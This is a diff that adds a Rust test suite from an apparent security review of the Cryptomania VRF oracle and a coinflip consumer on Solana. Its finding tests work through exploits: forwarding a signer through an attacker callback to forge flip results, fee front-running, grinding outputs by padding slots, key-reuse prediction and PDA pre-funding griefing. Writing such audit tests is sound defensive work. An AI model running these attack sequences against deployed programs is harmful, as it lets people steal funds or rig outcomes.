@@ -1,0 +1,597 @@
+//! Money and trust review of Cryptomania (see programs/REVIEW.md). Each `finding_*` test asserts the
+//! safe behaviour and FAILS against the current program, demonstrating the finding. Each `sound_*`
+//! test passes and records a check that held.
+//!
+//! Build first: `cargo build-sbf` in programs/cryptomania, programs/coinflip and
+//! programs/tests/evil-callback (a review-only attacker program, never deploy it).
+use litesvm::LiteSVM;
+use solana_address::Address;
+use solana_instruction::{AccountMeta, Instruction};
+use solana_keypair::Keypair;
+use solana_signer::Signer;
+use solana_transaction::Transaction;
+use table_vrf::table::{Proof, PublicKey, SecretKey};
+use table_vrf::{Seed, Slot};
+
+const REQUEST_LEN: usize = 624;
+const ORACLE_LEN: usize = 224;
+const FEE: u64 = 1_000_000;
+const PENALTY: u64 = 5_000_000;
+const TIMEOUT: u64 = 100;
+const SOL: u64 = 1_000_000_000;
+const TX_FEE: u64 = 5_000;
+
+fn id() -> Address { "CMAJcfq5BG2175jLtnQ5uFgvGNw9g1ahGss2teqSfdtK".parse().unwrap() }
+fn flip_id() -> Address { "FPr7VQyBeR9FwbXbZZNJhe9xjvgdLCKazk3oH9JoVBwx".parse().unwrap() }
+/// Any address works for the attacker program; it is loaded under this one.
+fn evil_id() -> Address { Address::new_from_array([0xEE; 32]) }
+fn sys() -> Address { Address::default() }
+fn pda(seeds: &[&[u8]], p: &Address) -> Address { Address::find_program_address(seeds, p).0 }
+fn identity() -> Address { pda(&[b"identity"], &id()) }
+fn so(rel: &str) -> Vec<u8> {
+    let p = format!("{}/../{rel}", env!("CARGO_MANIFEST_DIR"));
+    std::fs::read(&p).unwrap_or_else(|e| panic!("{p}: {e} (run cargo build-sbf first)"))
+}
+fn w(k: Address) -> AccountMeta { AccountMeta::new(k, false) }
+fn r(k: Address) -> AccountMeta { AccountMeta::new_readonly(k, false) }
+fn ws(k: Address) -> AccountMeta { AccountMeta::new(k, true) }
+fn rs(k: Address) -> AccountMeta { AccountMeta::new_readonly(k, true) }
+fn u64_at(d: &[u8], o: usize) -> u64 { u64::from_le_bytes(d[o..o + 8].try_into().unwrap()) }
+fn u32_at(d: &[u8], o: usize) -> u32 { u32::from_le_bytes(d[o..o + 4].try_into().unwrap()) }
+fn seed(n: u8) -> [u8; 32] { [n; 32] }
+fn seed_u32(tag: u8, n: u32) -> [u8; 32] {
+    let mut s = [tag; 32];
+    s[..4].copy_from_slice(&n.to_le_bytes());
+    s
+}
+
+fn new_key(byte: u8) -> SecretKey {
+    let mut s = [byte; 32];
+    s[0] = byte.wrapping_mul(31).wrapping_add(7);
+    SecretKey::generate(Seed::from_bytes(&s))
+}
+
+fn message(request: &Address) -> Vec<u8> {
+    let mut m = b"cryptomania/v1/randomness".to_vec();
+    m.extend_from_slice(id().as_ref());
+    m.extend_from_slice(request.as_ref());
+    m
+}
+
+fn init_ix(authority: &Address, key: &PublicKey, fee: u64, penalty: u64, timeout: u64) -> Instruction {
+    let oracle = pda(&[b"oracle", authority.as_ref()], &id());
+    let mut d = vec![0u8];
+    d.extend_from_slice(&key.to_bytes());
+    d.extend_from_slice(&fee.to_le_bytes());
+    d.extend_from_slice(&penalty.to_le_bytes());
+    d.extend_from_slice(&timeout.to_le_bytes());
+    Instruction { program_id: id(), accounts: vec![ws(*authority), w(oracle), r(sys())], data: d }
+}
+
+struct Env {
+    svm: LiteSVM,
+    authority: Keypair,
+    oracle: Address,
+    key: SecretKey,
+}
+
+type Res = Result<u64, String>;
+
+fn bare_svm() -> LiteSVM {
+    let mut svm = LiteSVM::new();
+    svm.add_program(id(), &so("cryptomania/target/deploy/cryptomania.so")).unwrap();
+    svm.add_program(flip_id(), &so("coinflip/target/deploy/coinflip.so")).unwrap();
+    svm.add_program(evil_id(), &so("tests/evil-callback/target/deploy/evil_callback.so")).unwrap();
+    svm.warp_to_slot(1_000);
+    svm
+}
+
+fn send_on(svm: &mut LiteSVM, signers: &[&Keypair], ixs: Vec<Instruction>) -> Res {
+    svm.expire_blockhash();
+    let tx = Transaction::new_signed_with_payer(&ixs, Some(&signers[0].pubkey()), signers, svm.latest_blockhash());
+    match svm.send_transaction(tx) {
+        Ok(m) => Ok(m.compute_units_consumed),
+        Err(e) => Err(format!("{:?} | {}", e.err, e.meta.logs.join(" / "))),
+    }
+}
+
+impl Env {
+    fn new(stake: u64) -> Self {
+        let mut svm = bare_svm();
+        let authority = Keypair::new();
+        svm.airdrop(&authority.pubkey(), 100 * SOL).unwrap();
+        let oracle = pda(&[b"oracle", authority.pubkey().as_ref()], &id());
+        let key = new_key(1);
+        let mut env = Env { svm, authority, oracle, key };
+        let a = env.authority.insecure_clone();
+        let ix = init_ix(&a.pubkey(), &env.key.public_key(), FEE, PENALTY, TIMEOUT);
+        env.send(&[&a], vec![ix]).unwrap();
+        if stake > 0 {
+            env.transfer(&a, &oracle, stake);
+        }
+        env
+    }
+
+    fn send(&mut self, signers: &[&Keypair], ixs: Vec<Instruction>) -> Res { send_on(&mut self.svm, signers, ixs) }
+
+    fn transfer(&mut self, from: &Keypair, to: &Address, lamports: u64) {
+        let ix = solana_system_interface::instruction::transfer(&from.pubkey(), to, lamports);
+        self.send(&[from], vec![ix]).unwrap();
+    }
+
+    fn user(&mut self) -> Keypair {
+        let k = Keypair::new();
+        self.svm.airdrop(&k.pubkey(), 10 * SOL).unwrap();
+        k
+    }
+
+    fn request_ix_on(
+        &self,
+        oracle: &Address,
+        requester: &Address,
+        seed: [u8; 32],
+        callback: Option<(Address, Vec<u8>, Vec<(Address, bool)>)>,
+    ) -> (Address, Instruction) {
+        let req = pda(&[b"request", oracle.as_ref(), requester.as_ref(), &seed], &id());
+        let mut d = vec![4u8];
+        d.extend_from_slice(&seed);
+        match callback {
+            None => d.push(0),
+            Some((prog, data, accts)) => {
+                d.push(1);
+                d.extend_from_slice(prog.as_ref());
+                d.push(data.len() as u8);
+                d.extend_from_slice(&data);
+                d.push(accts.len() as u8);
+                for (a, wr) in accts {
+                    d.extend_from_slice(a.as_ref());
+                    d.push(wr as u8);
+                }
+            }
+        }
+        (req, Instruction { program_id: id(), accounts: vec![ws(*requester), w(*oracle), w(req), r(sys())], data: d })
+    }
+
+    fn request_ix(&self, requester: &Address, seed: [u8; 32], cb: Option<(Address, Vec<u8>, Vec<(Address, bool)>)>) -> (Address, Instruction) {
+        self.request_ix_on(&self.oracle, requester, seed, cb)
+    }
+
+    fn request(&mut self, requester: &Keypair, seed: [u8; 32]) -> Result<Address, String> {
+        let (req, ix) = self.request_ix(&requester.pubkey(), seed, None);
+        self.send(&[requester], vec![ix]).map(|_| req)
+    }
+
+    fn fulfill_with(&mut self, oracle: &Address, proof: &[u8], payer: &Keypair, req: &Address) -> Res {
+        let mut d = vec![5u8];
+        d.extend_from_slice(proof);
+        let ix = Instruction { program_id: id(), accounts: vec![w(*oracle), w(*req)], data: d };
+        self.send(&[payer], vec![ix])
+    }
+
+    fn fulfill_on(&mut self, oracle: &Address, key: &SecretKey, payer: &Keypair, req: &Address) -> Res {
+        let proof = key.prove(Slot::new(self.vrf_slot(req)).unwrap()).to_bytes();
+        self.fulfill_with(oracle, &proof, payer, req)
+    }
+
+    fn fulfill(&mut self, payer: &Keypair, req: &Address) -> Res {
+        let proof = self.key.prove(Slot::new(self.vrf_slot(req)).unwrap()).to_bytes();
+        let oracle = self.oracle;
+        self.fulfill_with(&oracle, &proof, payer, req)
+    }
+
+    fn data(&self, a: &Address) -> Vec<u8> { self.svm.get_account(a).map(|x| x.data).unwrap_or_default() }
+    fn lamports(&self, a: &Address) -> u64 { self.svm.get_account(a).map(|x| x.lamports).unwrap_or(0) }
+    fn vrf_slot(&self, req: &Address) -> u32 { u32_at(&self.data(req), 152) }
+    fn randomness(&self, req: &Address) -> [u8; 32] { self.data(req)[192..224].try_into().unwrap() }
+    fn oracle_u64(&self, off: usize) -> u64 { u64_at(&self.data(&self.oracle), off) }
+    fn next_slot(&self) -> u32 { u32_at(&self.data(&self.oracle), 88) }
+    fn rent(&self, len: usize) -> u64 { self.svm.minimum_balance_for_rent_exemption(len) }
+    fn warp(&mut self, by: u64) {
+        let now = self.svm.get_sysvar::<solana_clock::Clock>().slot;
+        self.svm.warp_to_slot(now + by);
+    }
+}
+
+fn custom(r: &Res, code: u32) -> bool { matches!(r, Err(e) if e.contains(&format!("Custom({code})"))) }
+
+fn set_terms_ix(authority: &Address, oracle: &Address, fee: u64, penalty: u64, timeout: u64) -> Instruction {
+    Instruction {
+        program_id: id(),
+        accounts: vec![rs(*authority), w(*oracle)],
+        data: [vec![2u8], fee.to_le_bytes().to_vec(), penalty.to_le_bytes().to_vec(), timeout.to_le_bytes().to_vec()].concat(),
+    }
+}
+
+fn rotate_ix(authority: &Address, oracle: &Address, key: &PublicKey) -> Instruction {
+    Instruction { program_id: id(), accounts: vec![rs(*authority), w(*oracle)], data: [vec![1u8], key.to_bytes().to_vec()].concat() }
+}
+
+fn withdraw_ix(authority: &Address, oracle: &Address, to: &Address, amount: u64) -> Instruction {
+    Instruction { program_id: id(), accounts: vec![rs(*authority), w(*oracle), w(*to)], data: [vec![3u8], amount.to_le_bytes().to_vec()].concat() }
+}
+
+fn cancel_ix(requester: &Address, oracle: &Address, req: &Address) -> Instruction {
+    Instruction { program_id: id(), accounts: vec![ws(*requester), w(*oracle), w(*req)], data: vec![7] }
+}
+
+// ── coinflip helpers ─────────────────────────────────────────────────────
+
+fn flip_requester() -> Address { pda(&[b"requester"], &flip_id()) }
+
+fn flip_accounts(oracle: &Address, player: &Address, s: [u8; 32]) -> (Address, Address) {
+    let flip = pda(&[b"flip", player.as_ref(), &s], &flip_id());
+    let req = pda(&[b"request", oracle.as_ref(), flip_requester().as_ref(), &s], &id());
+    (flip, req)
+}
+
+fn flip_ix(oracle: &Address, player: &Address, s: [u8; 32], guess: u8) -> Instruction {
+    let (flip, req) = flip_accounts(oracle, player, s);
+    let mut d = vec![0u8];
+    d.extend_from_slice(&s);
+    d.push(guess);
+    Instruction {
+        program_id: flip_id(),
+        accounts: vec![ws(*player), w(flip), w(flip_requester()), w(*oracle), w(req), r(sys()), r(id())],
+        data: d,
+    }
+}
+
+fn callback_ix(req: Address, program: Address, accts: Vec<AccountMeta>) -> Instruction {
+    let mut accounts = vec![w(req), r(program), r(identity())];
+    accounts.extend(accts);
+    Instruction { program_id: id(), accounts, data: vec![6] }
+}
+
+/// A flip's result byte: 0 unsettled, 1 won, 2 lost; None if the flip does not exist.
+fn flip_result(e: &Env, flip: &Address) -> Option<u8> {
+    let f = e.data(flip);
+    (f.len() == 112).then(|| f[105])
+}
+
+// ═════════════════════════════════════════════════════════════════════════
+// Finding 1 (critical): the identity signer is forwardable.
+// ═════════════════════════════════════════════════════════════════════════
+
+/// Anyone can register their own program as a request's callback. Cryptomania then invokes it with
+/// the shared identity PDA as a signer, and signer privileges carry into nested CPIs. The attacker's
+/// program calls coinflip's Settle with that signer and forged data (coinflip's requester PDA, the
+/// victim flip's request, chosen randomness). Coinflip's two documented checks both pass.
+#[test]
+fn finding_1_identity_signer_is_forwarded_and_coinflip_takes_forged_randomness() {
+    let mut e = Env::new(SOL);
+    let player = e.user();
+    let oracle = e.oracle;
+    let mut forged = 0;
+    for n in 0..4u8 {
+        let s = seed(100 + n);
+        let guess = n % 2;
+        let (flip, flip_req) = flip_accounts(&oracle, &player.pubkey(), s);
+
+        // 1. The player's own request, callback = attacker program, listing the flip it will create.
+        let (att, ix) = e.request_ix(&player.pubkey(), seed(200 + n), Some((evil_id(), vec![], vec![(flip_id(), false), (flip, true)])));
+        e.send(&[&player], vec![ix]).unwrap();
+        // 2. The oracle fulfils it honestly.
+        e.fulfill(&player, &att).unwrap();
+        // 3. An early callback (e.g. by the oracle node) fails on purpose: the callback stays armed.
+        let cb = callback_ix(att, evil_id(), vec![r(flip_id()), w(flip)]);
+        assert!(e.send(&[&player], vec![cb.clone()]).is_err());
+        assert_eq!(e.data(&att)[157], 1, "callback still waiting");
+
+        // 4. One transaction: place the flip, then fire the armed callback.
+        let res = e.send(&[&player], vec![flip_ix(&oracle, &player.pubkey(), s, guess), cb]);
+        if flip_result(&e, &flip).is_some_and(|x| x != 0) {
+            forged += 1;
+            assert!(res.is_ok());
+            assert_eq!(flip_result(&e, &flip), Some(1), "forged flip won");
+            assert_eq!(e.data(&flip)[72..104], [guess; 32], "stored randomness is the forged value");
+            assert_eq!(e.data(&flip_req)[156], 0, "the flip's real request is still pending");
+        }
+    }
+    assert_eq!(forged, 0, "{forged}/4 flips were settled (and won) by forged callbacks before their own request was fulfilled");
+}
+
+// ═════════════════════════════════════════════════════════════════════════
+// Finding 2 (high): a request has no bound on the fee (or penalty, timeout).
+// ═════════════════════════════════════════════════════════════════════════
+
+/// The client reads fee = 0.001 SOL and sends its request. The authority's SetTerms lands first
+/// (same slot, a bundle, or just between the read and the send). The request takes the new fee.
+#[test]
+fn finding_2_authority_raises_the_fee_under_a_request_in_flight() {
+    let mut e = Env::new(SOL);
+    let u = e.user(); // 10 SOL
+    let quoted = e.oracle_u64(152);
+    assert_eq!(quoted, FEE);
+    let (req, ix) = e.request_ix(&u.pubkey(), seed(1), None);
+
+    let a = e.authority.insecure_clone();
+    let st = set_terms_ix(&a.pubkey(), &e.oracle, 9 * SOL, 0, 10_000_000);
+    e.send(&[&a], vec![st]).unwrap();
+
+    let before = e.lamports(&u.pubkey());
+    let landed = e.send(&[&u], vec![ix]).is_ok();
+    let spent = before - e.lamports(&u.pubkey());
+    if landed {
+        // End state: the oracle fulfils, the 9 SOL fee becomes free stake, the authority takes it.
+        e.fulfill(&a, &req).unwrap();
+        let sink = Keypair::new().pubkey();
+        e.send(&[&a], vec![withdraw_ix(&a.pubkey(), &e.oracle, &sink, 9 * SOL)]).unwrap();
+        println!("requester spent {spent} lamports; authority withdrew {} lamports", e.lamports(&sink));
+        assert_eq!(u64_at(&e.data(&req), 176), 0, "and the request was made with zero penalty");
+    }
+    assert!(
+        spent <= e.rent(REQUEST_LEN) + quoted + TX_FEE,
+        "requester paid {spent} lamports for a request quoted at a {quoted}-lamport fee"
+    );
+}
+
+// ═════════════════════════════════════════════════════════════════════════
+// Finding 3 (high): the authority picks a request's output by padding the slot counter.
+// ═════════════════════════════════════════════════════════════════════════
+
+/// The authority knows every slot's output on every message. Once it knows a request's address
+/// (from the transaction before it lands, or because the seed is predictable), it computes the
+/// output at the next few slots and lands that many requests of its own first. Its fees come back
+/// to its own oracle and the rent comes back on Close, so it pays only transaction fees.
+#[test]
+fn finding_3_authority_picks_output_by_padding_slots() {
+    let mut e = Env::new(10 * SOL);
+    let a = e.authority.insecure_clone();
+    let victims = 8u8;
+    let mut hits = 0;
+    let mut padding = vec![];
+    let start = e.lamports(&a.pubkey()) + e.lamports(&e.oracle);
+    let mut txs = 0u64;
+    for n in 0..victims {
+        let v = e.user();
+        let vs = seed(n + 1);
+        let victim_req = pda(&[b"request", e.oracle.as_ref(), v.pubkey().as_ref(), &vs], &id());
+        // The authority wants the low bit to be 1 (e.g. "house wins").
+        let next = e.next_slot();
+        let k = (next..next + 64)
+            .find(|&k| e.key.evaluate(Slot::new(k).unwrap(), &message(&victim_req)).to_bytes()[0] & 1 == 1)
+            .unwrap();
+        for d in next..k {
+            let dummy = e.request(&a, seed_u32(0xD0 + n, d)).unwrap();
+            e.fulfill(&a, &dummy).unwrap();
+            let close = Instruction { program_id: id(), accounts: vec![ws(a.pubkey()), w(dummy)], data: vec![8] };
+            e.send(&[&a], vec![close]).unwrap();
+            txs += 3;
+        }
+        padding.push(k - next);
+        let req = e.request(&v, vs).unwrap();
+        assert_eq!(e.vrf_slot(&req), k);
+        e.fulfill(&a, &req).unwrap();
+        txs += 1;
+        if e.randomness(&req)[0] & 1 == 1 {
+            hits += 1;
+        }
+    }
+    let end = e.lamports(&a.pubkey()) + e.lamports(&e.oracle);
+    let victim_fees = victims as u64 * FEE;
+    println!(
+        "padding per victim {padding:?}; authority+oracle net change {} lamports = victim fees {victim_fees} - {} tx fees",
+        end as i64 - start as i64,
+        txs * TX_FEE
+    );
+    assert!(hits < victims, "the authority chose the low bit of all {victims} victims' randomness");
+}
+
+// ═════════════════════════════════════════════════════════════════════════
+// Finding 4 (medium): rotation accepts an already-used key, so opened slots are reused.
+// ═════════════════════════════════════════════════════════════════════════
+
+/// Slot 0's secret is public once its first request is fulfilled. The authority rotates to the same
+/// key (a backup restore, a config slip, or on purpose); next_slot resets to 0. A third party now
+/// computes any request's output from public data before making it, and grinds its seed to win.
+#[test]
+fn finding_4_rotating_to_an_opened_key_makes_outputs_predictable() {
+    let mut e = Env::new(SOL);
+    let u = e.user();
+    let first = e.request(&u, seed(1)).unwrap();
+    e.fulfill(&u, &first).unwrap();
+    let public_proof = Proof::from_bytes(&e.key.prove(Slot::new(0).unwrap()).to_bytes()).unwrap(); // from the Fulfill tx
+    let public_key = PublicKey::from_bytes(&e.data(&e.oracle)[40..88]).unwrap(); // from the oracle account
+
+    let a = e.authority.insecure_clone();
+    let rot = rotate_ix(&a.pubkey(), &e.oracle, &public_key);
+    let rotated = e.send(&[&a], vec![rot]).is_ok();
+    e.warp(150);
+
+    // A player who holds no secret grinds a seed whose output has low bit 1 at slot 0.
+    let player = e.user();
+    let (chosen, predicted) = (0u32..)
+        .map(|i| {
+            let s = seed_u32(0x5E, i);
+            let req = pda(&[b"request", e.oracle.as_ref(), player.pubkey().as_ref(), &s], &id());
+            (s, public_key.verify(Slot::new(0).unwrap(), &message(&req), &public_proof).unwrap().to_bytes())
+        })
+        .find(|(_, out)| out[0] & 1 == 1)
+        .unwrap();
+    let req = e.request(&player, chosen).unwrap();
+    e.fulfill(&a, &req).unwrap();
+    println!("rotation to the same key accepted: {rotated}; new request got slot {}", e.vrf_slot(&req));
+    assert_ne!(e.randomness(&req), predicted, "a third party predicted and chose the output from public data");
+}
+
+// ═════════════════════════════════════════════════════════════════════════
+// Finding 5 (medium): pre-funding a PDA blocks its creation.
+// ═════════════════════════════════════════════════════════════════════════
+
+/// Anyone who sends the rent minimum to ["oracle", authority] before InitOracle blocks that authority
+/// from ever creating its oracle (one per authority), and the lamports are stranded. INTERFACE.md
+/// tells stakers to fund the PDA by plain transfer, so a staker who funds early does this by accident.
+#[test]
+fn finding_5a_prefunded_oracle_pda_blocks_init_forever() {
+    let mut svm = bare_svm();
+    let authority = Keypair::new();
+    let griefer = Keypair::new();
+    svm.airdrop(&authority.pubkey(), 10 * SOL).unwrap();
+    svm.airdrop(&griefer.pubkey(), SOL).unwrap();
+    let oracle = pda(&[b"oracle", authority.pubkey().as_ref()], &id());
+    let dust = svm.minimum_balance_for_rent_exemption(0);
+    send_on(&mut svm, &[&griefer], vec![solana_system_interface::instruction::transfer(&griefer.pubkey(), &oracle, dust)]).unwrap();
+
+    let init = send_on(&mut svm, &[&authority], vec![init_ix(&authority.pubkey(), &new_key(1).public_key(), FEE, PENALTY, TIMEOUT)]);
+    assert!(init.is_ok(), "InitOracle blocked by {dust} lamports sent to the oracle PDA: {init:?}");
+}
+
+/// The same for a request PDA. A consumer that derives its seed from public state (a round number)
+/// can never get randomness for that round. Coinflip's whole Flip fails.
+#[test]
+fn finding_5b_prefunded_request_pda_blocks_the_request() {
+    let mut e = Env::new(SOL);
+    let (u, griefer) = (e.user(), e.user());
+    let (req, ix) = e.request_ix(&u.pubkey(), seed_u32(0x70, 42), None); // e.g. round 42
+    let dust = e.rent(0);
+    e.transfer(&griefer, &req, dust);
+    let res = e.send(&[&u], vec![ix]);
+
+    let player = e.user();
+    let (_, flip_req) = flip_accounts(&e.oracle, &player.pubkey(), seed(7));
+    e.transfer(&griefer, &flip_req, dust);
+    let flip = e.send(&[&player], vec![flip_ix(&e.oracle.clone(), &player.pubkey(), seed(7), 1)]);
+    println!("coinflip with a pre-funded request PDA: {}", if flip.is_ok() { "ok" } else { "failed" });
+    assert!(res.is_ok(), "request blocked by {dust} lamports sent to its PDA: {res:?}");
+}
+
+// ═════════════════════════════════════════════════════════════════════════
+// Finding 6 (medium, example consumer): coinflip lets the player pick the oracle.
+// ═════════════════════════════════════════════════════════════════════════
+
+/// The player runs their own oracle, so they know every output in advance. They grind the flip seed
+/// until the output at their oracle's next slot matches the guess, then flip through coinflip.
+#[test]
+fn finding_6_coinflip_player_with_own_oracle_wins_every_flip() {
+    let mut e = Env::new(SOL);
+    let player = e.user();
+    let own_key = new_key(9);
+    e.send(&[&player], vec![init_ix(&player.pubkey(), &own_key.public_key(), 0, 0, 50)]).unwrap();
+    let own_oracle = pda(&[b"oracle", player.pubkey().as_ref()], &id());
+    let mut wins = 0;
+    for n in 0..6u32 {
+        let guess = (n % 2) as u8;
+        let next = u32_at(&e.data(&own_oracle), 88);
+        let s = (0u32..)
+            .map(|i| seed_u32(0xF0 + n as u8, i))
+            .find(|s| {
+                let (_, req) = flip_accounts(&own_oracle, &player.pubkey(), *s);
+                own_key.evaluate(Slot::new(next).unwrap(), &message(&req)).to_bytes()[0] & 1 == guess
+            })
+            .unwrap();
+        let (flip, req) = flip_accounts(&own_oracle, &player.pubkey(), s);
+        e.send(&[&player], vec![flip_ix(&own_oracle, &player.pubkey(), s, guess)]).unwrap();
+        e.fulfill_on(&own_oracle, &own_key, &player, &req).unwrap();
+        e.send(&[&player], vec![callback_ix(req, flip_id(), vec![w(flip)])]).unwrap();
+        if flip_result(&e, &flip) == Some(1) {
+            wins += 1;
+        }
+    }
+    assert!(wins < 6, "the player won all {wins} flips through an oracle they run");
+}
+
+// ═════════════════════════════════════════════════════════════════════════
+// Finding 7 (low, example consumer): a withheld coinflip request can never be cancelled.
+// ═════════════════════════════════════════════════════════════════════════
+
+/// Cancel needs the requester's signature, and coinflip's requester PDA has no Cancel or Close path.
+/// If the oracle withholds, the player's fee and rent stay in the request forever, the flip never
+/// resolves, and the penalty is never paid (it stays locked in the oracle).
+#[test]
+fn finding_7_withheld_coinflip_request_cannot_be_cancelled() {
+    let mut e = Env::new(SOL);
+    let player = e.user();
+    let s = seed(3);
+    let oracle = e.oracle;
+    e.send(&[&player], vec![flip_ix(&oracle, &player.pubkey(), s, 1)]).unwrap();
+    let (flip, req) = flip_accounts(&oracle, &player.pubkey(), s);
+    e.warp(TIMEOUT + 10);
+    let res = e.send(&[&player], vec![cancel_ix(&player.pubkey(), &oracle, &req)]);
+    assert!(custom(&res, 6012));
+    println!(
+        "after the deadline: request holds {} lamports, oracle locked {}, flip result {:?}",
+        e.lamports(&req),
+        e.oracle_u64(176),
+        flip_result(&e, &flip)
+    );
+    assert_eq!(e.lamports(&req), e.rent(REQUEST_LEN), "the player's fee is still held in the request after the deadline");
+}
+
+// ═════════════════════════════════════════════════════════════════════════
+// Checks that held.
+// ═════════════════════════════════════════════════════════════════════════
+
+/// Top slot 2^20 - 1 (odd at every level) verifies against the crate's proof and output; the next
+/// request is refused with KeyExhausted.
+#[test]
+fn sound_top_slot_matches_crate_and_exhaustion_is_refused() {
+    let mut e = Env::new(SOL);
+    let u = e.user();
+    let mut acct = e.svm.get_account(&e.oracle).unwrap();
+    acct.data[88..92].copy_from_slice(&((1u32 << 20) - 1).to_le_bytes());
+    e.svm.set_account(e.oracle, acct).unwrap();
+    let req = e.request(&u, seed(1)).unwrap();
+    assert_eq!(e.vrf_slot(&req), (1 << 20) - 1);
+    e.fulfill(&u, &req).unwrap();
+    let top = Slot::new((1 << 20) - 1).unwrap();
+    assert_eq!(e.randomness(&req), e.key.evaluate(top, &message(&req)).to_bytes());
+    assert!(custom(&e.request(&u, seed(2)).map(|_| 0), 6003));
+}
+
+/// The same account in two roles fails cleanly or nets to zero.
+#[test]
+fn sound_duplicate_accounts_do_not_move_value() {
+    let mut e = Env::new(SOL);
+    let u = e.user();
+    let req = e.request(&u, seed(1)).unwrap();
+    let proof = e.key.prove(Slot::new(0).unwrap()).to_bytes();
+    // Fulfill with request as both oracle and request.
+    let mut d = vec![5u8];
+    d.extend_from_slice(&proof);
+    let ix = Instruction { program_id: id(), accounts: vec![w(req), w(req)], data: d.clone() };
+    assert!(e.send(&[&u], vec![ix]).is_err());
+    // Fulfill with oracle as both.
+    let ix = Instruction { program_id: id(), accounts: vec![w(e.oracle), w(e.oracle)], data: d };
+    assert!(e.send(&[&u], vec![ix]).is_err());
+    // Withdraw to the oracle itself: no change, floor still enforced.
+    let a = e.authority.insecure_clone();
+    let free = e.lamports(&e.oracle) - e.rent(ORACLE_LEN) - PENALTY;
+    let before = e.lamports(&e.oracle);
+    e.send(&[&a], vec![withdraw_ix(&a.pubkey(), &e.oracle, &e.oracle.clone(), free)]).unwrap();
+    assert_eq!(e.lamports(&e.oracle), before);
+    assert!(custom(&e.send(&[&a], vec![withdraw_ix(&a.pubkey(), &e.oracle, &e.oracle.clone(), free + 1)]), 6013));
+    // Cancel with the oracle passed as the request, after the deadline.
+    e.warp(TIMEOUT + 1);
+    let ix = Instruction { program_id: id(), accounts: vec![ws(u.pubkey()), w(e.oracle), w(e.oracle)], data: vec![7] };
+    assert!(e.send(&[&u], vec![ix]).is_err());
+    // Closing then re-creating the same request PDA gives a fresh slot, never the old one.
+    e.send(&[&u], vec![cancel_ix(&u.pubkey(), &e.oracle.clone(), &req)]).unwrap();
+    let close = Instruction { program_id: id(), accounts: vec![ws(u.pubkey()), w(req)], data: vec![8] };
+    e.send(&[&u], vec![close]).unwrap();
+    let again = e.request(&u, seed(1)).unwrap();
+    assert_eq!(again, req);
+    assert_eq!(e.vrf_slot(&again), 1);
+    assert_eq!(e.oracle_u64(176), PENALTY, "locked = one pending penalty");
+    assert_eq!(e.oracle_u64(184), 1, "pending_count = 1");
+}
+
+/// A callback that names the system program (all-zero address) is refused at Request, and a
+/// callback whose target fails leaves the request waiting with no lamports moved.
+#[test]
+fn sound_callback_refuses_system_program_and_failed_callback_moves_nothing() {
+    let mut e = Env::new(SOL);
+    let u = e.user();
+    let oracle = e.oracle;
+    let (_, ix) = e.request_ix(&u.pubkey(), seed(1), Some((sys(), vec![2, 0, 0, 0], vec![(oracle, true)])));
+    assert!(custom(&e.send(&[&u], vec![ix]), 6011));
+    // The attacker program as callback, listing the oracle and the request itself as writable.
+    let s = seed(2);
+    let req = pda(&[b"request", oracle.as_ref(), u.pubkey().as_ref(), &s], &id());
+    let (_, ix) = e.request_ix(&u.pubkey(), s, Some((evil_id(), vec![], vec![(oracle, true), (req, true)])));
+    e.send(&[&u], vec![ix]).unwrap();
+    e.fulfill(&u, &req).unwrap();
+    let (o_before, r_before) = (e.lamports(&oracle), e.lamports(&req));
+    assert!(e.send(&[&u], vec![callback_ix(req, evil_id(), vec![w(oracle), w(req)])]).is_err());
+    assert_eq!((e.lamports(&oracle), e.lamports(&req)), (o_before, r_before));
+    assert_eq!(e.data(&req)[157], 1, "still waiting");
+}
